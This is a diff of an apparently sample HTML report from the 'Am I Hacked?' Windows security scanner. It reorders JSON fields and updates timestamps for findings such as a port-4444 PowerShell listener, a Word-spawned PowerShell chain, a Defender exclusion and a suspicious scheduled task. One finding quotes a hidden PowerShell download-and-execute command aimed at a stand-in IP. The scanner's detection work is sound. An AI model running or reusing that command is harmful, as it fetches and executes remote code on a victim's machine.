@@ -634,8 +634,8 @@
             <div><span class="label">OS</span><span class="value">Microsoft Windows 11 Pro</span></div>
             <div><span class="label">Build</span><span class="value">26100</span></div>
             <div><span class="label">Admin</span><span class="value">Yes</span></div>
-            <div><span class="label">Scan Time</span><span class="value">2026-12-16 21:54:12</span></div>
-            <div><span class="label">Duration</span><span class="value">0.5s</span></div>
+            <div><span class="label">Scan Time</span><span class="value">2026-12-16 22:02:25</span></div>
+            <div><span class="label">Duration</span><span class="value">2s</span></div>
             <div><span class="label">PowerShell</span><span class="value">7.6.11</span></div>
         </div>
 
@@ -673,11 +673,11 @@
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;Process&quot;: &quot;powershell.exe&quot;,
-  &quot;PID&quot;: 7312,
   &quot;LocalAddresses&quot;: &quot;0.0.0.0&quot;,
+  &quot;Process&quot;: &quot;powershell.exe&quot;,
   &quot;Port&quot;: 4444,
-  &quot;ProcessPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;
+  &quot;ProcessPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;,
+  &quot;PID&quot;: 7312
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-NET-UNUSUAL-LISTENER</code> &middot; key <code>4444|powershell.exe</code></div>
@@ -710,12 +710,12 @@
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
   &quot;ChildPath&quot;: &quot;C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe&quot;,
-  &quot;ParentPID&quot;: 5120,
   &quot;ChildCommandLine&quot;: &quot;powershell.exe -nop -w hidden -c IEX ((New-Object Net.WebClient).DownloadString(&#39;http://203.0.113.24/a&#39;))&quot;,
-  &quot;ParentPath&quot;: &quot;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&quot;,
   &quot;ChildName&quot;: &quot;powershell.exe&quot;,
+  &quot;ChildPID&quot;: 7312,
+  &quot;ParentPath&quot;: &quot;C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE&quot;,
   &quot;ParentName&quot;: &quot;WINWORD.EXE&quot;,
-  &quot;ChildPID&quot;: 7312
+  &quot;ParentPID&quot;: 5120
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-PROC-SUSPICIOUS-CHAIN</code> &middot; key <code>WINWORD.EXE|powershell.exe</code></div>
@@ -734,12 +734,12 @@
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;TempDir&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp&quot;,
-  &quot;PID&quot;: 8840,
   &quot;VersionInfo&quot;: null,
-  &quot;Path&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp\\svc_upd.exe&quot;,
+  &quot;PID&quot;: 8840,
   &quot;CommandLine&quot;: &quot;svc_upd.exe&quot;,
-  &quot;SignatureStatus&quot;: &quot;NotSigned&quot;
+  &quot;SignatureStatus&quot;: &quot;NotSigned&quot;,
+  &quot;Path&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp\\svc_upd.exe&quot;,
+  &quot;TempDir&quot;: &quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Temp&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-PROC-RUNNING-FROM-TEMP</code> &middot; key <code>C:\Users\REDACTED-USER\AppData\Local\Temp\svc_upd.exe</code></div>
@@ -771,10 +771,10 @@
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;BaselineDate&quot;: &quot;2026-11-15T09:12:00.0000000-05:00&quot;,
   &quot;TaskPath&quot;: &quot;\\Microsoft\\Windows\\&quot;,
-  &quot;TaskName&quot;: &quot;UpdateCheck&quot;,
-  &quot;Actions&quot;: &quot;C:\\Users\\Public\\Libraries\\updchk.exe -q&quot;
+  &quot;Actions&quot;: &quot;C:\\Users\\Public\\Libraries\\updchk.exe -q&quot;,
+  &quot;BaselineDate&quot;: &quot;2026-11-15T09:12:00.0000000-05:00&quot;,
+  &quot;TaskName&quot;: &quot;UpdateCheck&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-BASE-NEW-TASK</code> &middot; key <code>\Microsoft\Windows\UpdateCheck</code></div>
@@ -793,8 +793,8 @@
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;ExclusionType&quot;: &quot;Path&quot;,
   &quot;BaselineDate&quot;: &quot;2026-11-15T09:12:00.0000000-05:00&quot;,
+  &quot;ExclusionType&quot;: &quot;Path&quot;,
   &quot;Value&quot;: &quot;C:\\Users\\Public\\Libraries&quot;
 }</pre>
                 </div>
@@ -874,9 +874,9 @@
                                         <div class="finding-details">
                     <button class="details-toggle" onclick="toggleDetails(this)">Show Technical Details</button>
                     <pre class="details-content" style="display:none;">{
-  &quot;EntryName&quot;: &quot;OneDrive&quot;,
+  &quot;Value&quot;: &quot;\&quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\&quot; /background&quot;,
   &quot;RegistryKey&quot;: &quot;HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run&quot;,
-  &quot;Value&quot;: &quot;\&quot;C:\\Users\\REDACTED-USER\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\&quot; /background&quot;
+  &quot;EntryName&quot;: &quot;OneDrive&quot;
 }</pre>
                 </div>
                         <div class='finding-rule' title='Use these in config Suppressions as rule / key'>rule <code>AIH-FS-AUTORUN</code> &middot; key <code>HKCU:\Software\Microsoft\Windows\CurrentVersion\Run\OneDrive</code></div>
@@ -934,7 +934,7 @@
         </div>
 
         <div class="report-footer">
-            <p><strong>Am I Hacked?</strong> v0.7.0 &mdash; 2026-12-16 21:54:12</p>
+            <p><strong>Am I Hacked?</strong> v0.7.0 &mdash; 2026-12-16 22:02:25</p>
             <p>This report is a point-in-time assessment. It does not guarantee security.</p>
             <p style="margin-top:0.5rem;"><a href="https://github.com/TMHSDigital/Am-I-Hacked">github.com/TMHSDigital/Am-I-Hacked</a></p>
         </div>
